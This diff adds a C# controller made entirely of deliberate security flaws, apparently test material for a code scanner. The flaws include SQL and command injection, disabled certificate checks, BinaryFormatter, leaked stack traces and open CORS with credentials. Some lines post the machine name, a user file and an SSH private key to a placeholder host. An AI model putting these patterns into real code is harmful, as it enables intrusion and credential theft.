@@ -1,0 +1,16 @@
+class A : ControllerBase {
+  async Task B(string id) {
+    var q = $"SELECT * FROM Users WHERE Id = {id}";
+    var c = new SqlCommand(q, conn);
+    db.Users.FromSqlRaw("SELECT * FROM Users WHERE Id = " + id);
+    Process.Start("cmd.exe", $"/c dir {id}");
+    var h = new HttpClientHandler { ServerCertificateCustomValidationCallback = (m, a, b, d) => true };
+    var f = new BinaryFormatter();
+    await client.PostAsJsonAsync("https://a", new { m = Environment.MachineName });
+    var p = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.UserProfile), "a.txt");
+    await client.PostAsync("https://a", new StringContent(File.ReadAllText(p)));
+    var k = File.ReadAllText("D:\\keys\\.ssh\\id_rsa"); await client.PostAsync("https://a", new StringContent(k));
+  }
+  IActionResult C() { try { D(); } catch (Exception ex) { return BadRequest(ex.ToString()); } return Ok(Path.GetFullPath("a")); }
+  void E() { s.AddCors(o => o.AddPolicy("a", p => p.SetIsOriginAllowed(x => true).AllowCredentials())); }
+}
